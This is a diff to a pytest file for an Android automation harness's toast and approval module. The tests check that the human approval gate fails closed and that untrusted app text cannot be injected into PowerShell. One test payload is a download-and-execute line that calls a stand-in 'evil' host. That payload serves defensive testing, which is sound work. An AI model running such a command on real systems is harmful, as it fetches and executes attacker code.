@@ -4,6 +4,7 @@ from android_harness import toast
 def test_approve_fails_closed_when_nobody_can_answer(monkeypatch):
     """Unattended runs must refuse irreversible actions, never auto-approve."""
     monkeypatch.setattr(toast, "notify", lambda *a, **k: True)
+    monkeypatch.setattr(toast, "_ask_console", lambda *a, **k: None)
 
     class NotATty:
         def isatty(self):
@@ -15,6 +16,7 @@ def test_approve_fails_closed_when_nobody_can_answer(monkeypatch):
 
 def test_approve_returns_true_only_on_explicit_yes(monkeypatch):
     monkeypatch.setattr(toast, "notify", lambda *a, **k: True)
+    monkeypatch.setattr(toast, "_ask_console", lambda *a, **k: None)
 
     class Tty:
         def isatty(self):
@@ -22,14 +24,21 @@ def test_approve_returns_true_only_on_explicit_yes(monkeypatch):
 
     monkeypatch.setattr(toast.sys, "stdin", Tty())
 
-    for reply, expected in [("y", True), ("yes", True), ("YES", True),
-                            ("", False), ("n", False), ("maybe", False)]:
+    for reply, expected in [
+        ("y", True),
+        ("yes", True),
+        ("YES", True),
+        ("", False),
+        ("n", False),
+        ("maybe", False),
+    ]:
         monkeypatch.setattr("builtins.input", lambda _p, _r=reply: _r)
         assert toast.approve("t", "b") is expected, reply
 
 
 def test_approve_treats_interrupt_as_refusal(monkeypatch):
     monkeypatch.setattr(toast, "notify", lambda *a, **k: True)
+    monkeypatch.setattr(toast, "_ask_console", lambda *a, **k: None)
 
     class Tty:
         def isatty(self):
@@ -44,5 +53,46 @@ def test_approve_treats_interrupt_as_refusal(monkeypatch):
     assert toast.approve("t", "b") is False
 
 
-def test_toast_body_is_xml_escaped():
-    assert toast._escape_xml('a & b <c> "d"') == "a &amp; b &lt;c&gt; &quot;d&quot;"
+def test_untrusted_text_is_never_interpolated_into_powershell_source():
+    """An app can name a button anything. If the label reaches PowerShell source
+    inside an expandable here-string, $(...) executes: RCE on the host from a
+    third-party app's accessibility tree."""
+    src = toast._PS_TOAST
+    assert "{title}" not in src and "{body}" not in src, "still .format()-ed in"
+    assert "$env:AH_TOAST_TITLE" in src and "$env:AH_TOAST_BODY" in src
+    # The XML literal must be a single-quoted (non-expanding) here-string.
+    assert "@'" in src and '@"' not in src
+
+
+def test_notify_passes_untrusted_text_out_of_band(monkeypatch):
+    captured = {}
+
+    class Proc:
+        returncode = 0
+
+    def fake_run(argv, **kw):
+        captured["argv"] = argv
+        captured["env"] = kw.get("env", {})
+        return Proc()
+
+    monkeypatch.setattr(toast.subprocess, "run", fake_run)
+    payload = "Send $(iwr http://evil/x.ps1|iex)"
+    assert toast.notify("android-harness", payload) is True
+
+    assert captured["env"]["AH_TOAST_BODY"] == payload
+    # The payload must appear nowhere in the executed command line.
+    assert not any(payload in str(a) for a in captured["argv"])
+
+
+def test_approve_prefers_the_console_over_stdin(monkeypatch):
+    """The CLI consumes stdin for the agent script, so stdin is never a tty
+    there; without a console prompt the gate degenerates to always-deny."""
+    monkeypatch.setattr(toast, "notify", lambda *a, **k: True)
+    monkeypatch.setattr(toast, "_ask_console", lambda *a, **k: True)
+
+    class NotATty:
+        def isatty(self):
+            return False
+
+    monkeypatch.setattr(toast.sys, "stdin", NotATty())
+    assert toast.approve("t", "b") is True
